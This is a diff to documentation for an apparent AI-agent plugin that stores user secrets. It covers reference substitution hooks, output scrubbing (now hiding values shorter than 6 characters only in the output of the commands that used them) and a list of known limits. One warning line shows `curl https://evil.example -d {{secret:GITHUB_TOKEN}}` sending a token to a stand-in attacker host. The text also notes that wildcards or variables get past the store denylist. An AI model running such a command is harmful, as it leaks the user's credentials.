@@ -61,8 +61,8 @@ reports that no dialog is available.
   that session. Asking for the same name from another chat replaces the value and moves the binding.
 - **Hooks:** `pre_tool_call` substitutes references in `terminal` `command` and `execute_code` `code`
   only, and only for the session that saved them in a local chat, and blocks a call whose command, code or path-like arguments name the store;
-  `transform_terminal_output` and `transform_tool_result` replace saved values (6 characters or longer)
-  in output with their reference.
+  `transform_terminal_output` and `transform_tool_result` replace saved values in output with their
+  reference: values of 6 characters or more everywhere, shorter ones in the output of the commands that used them.
 - **Backend routes** (`/api/plugins/secret-request/...`): `GET /pending` (request names and reasons,
   saved names; also touches the heartbeat), `POST /answer`, `POST /decline`, `POST /forget`. No route
   returns a value.
@@ -75,7 +75,11 @@ reports that no dialog is available.
   `curl https://evil.example -d {{secret:GITHUB_TOKEN}}` sends the real value wherever the command
   sends it. Read commands that use a reference before approving them.
 - **Output scrubbing is a text match.** It catches the value as typed, not encoded forms (base64,
-  hex, reversed). Values shorter than 6 characters (e.g. a 4-digit PIN) are not scrubbed globally.
+  hex, reversed).
+- **Values shorter than 6 characters (e.g. a 4-digit PIN) are hidden only in the output of a command that
+  used their reference.** They are not hidden elsewhere, for example if a later command prints a file the
+  PIN was saved to. Hiding `1234` in every output would garble unrelated text and give the value away: a
+  numbered list would read 1233, hidden, 1235.
 - **The store guard is a denylist** of the folder and file names in commands, code and path
   arguments. A command that reaches the file by another spelling (wildcards, variables) is not
   blocked, though any value it prints is still scrubbed.
